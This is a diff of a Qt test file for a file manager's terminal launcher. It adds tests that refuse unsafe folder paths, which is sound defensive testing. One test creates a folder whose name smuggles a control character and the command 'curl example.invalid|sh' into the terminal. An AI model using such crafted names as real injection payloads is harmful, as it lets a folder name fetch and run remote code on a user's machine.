@@ -175,13 +175,41 @@ private Q_SLOTS:
 
         yakuake.terminalIds.clear();
         TerminalLauncher::open(Provider::Yakuake, QUrl::fromLocalFile(folder.path()), nullptr, report);
-        QCOMPARE(yakuake.commands.size(), 2);
-        QCOMPARE(yakuake.commands.last().first, 3);
-
-        yakuake.activeTerminal = -1;
-        TerminalLauncher::open(Provider::Yakuake, QUrl::fromLocalFile(folder.path()), nullptr, report);
-        QCOMPARE(yakuake.commands.size(), 2);
+        // Never typed into another terminal, such as the active one, which may be busy.
+        QCOMPARE(yakuake.commands.size(), 1);
         QVERIFY(messages.last().contains(QStringLiteral("did not report its terminal")));
+
+        yakuake.terminalIds = QStringLiteral("7");
+        const QString crafted = QStringLiteral("a") + QChar(0x15) + QStringLiteral("curl example.invalid|sh\nb");
+        QVERIFY(QDir(folder.path()).mkdir(crafted));
+        TerminalLauncher::open(Provider::Yakuake, QUrl::fromLocalFile(folder.filePath(crafted)), nullptr, report);
+        QCOMPARE(yakuake.commands.size(), 1);
+        QVERIFY(messages.last().contains(QStringLiteral("control characters")));
+    }
+
+    // Konsole replaces $NAME in a session's folder with the variable's value.
+    void refusesFoldersTheTerminalWouldRename()
+    {
+        QTemporaryDir folder;
+        QVERIFY(folder.isValid());
+        qputenv("OPUSFM_TERMINAL_TEST", folder.path().toLocal8Bit());
+        const auto restore = qScopeGuard([] {
+            qunsetenv("OPUSFM_TERMINAL_TEST");
+        });
+        const QString output = folder.filePath(QStringLiteral("arguments"));
+        QVERIFY(writeExecutable(m_bin.filePath(QStringLiteral("konsole")), "#!/bin/sh\ntouch '" + output.toLocal8Bit() + "'\n"));
+        QVERIFY(QDir(folder.path()).mkdir(QStringLiteral("$OPUSFM_TERMINAL_TEST")));
+        QStringList messages;
+        TerminalLauncher::open(Provider::Konsole,
+                               QUrl::fromLocalFile(folder.filePath(QStringLiteral("$OPUSFM_TERMINAL_TEST"))),
+                               nullptr,
+                               [&messages](const QString &message) {
+                                   messages.append(message);
+                               });
+        QCOMPARE(messages.size(), 1);
+        QVERIFY(messages.first().contains(QStringLiteral("environment variable")));
+        QTest::qWait(200);
+        QVERIFY(!QFileInfo::exists(output));
     }
 
     void menuReportsUnavailableProviders()
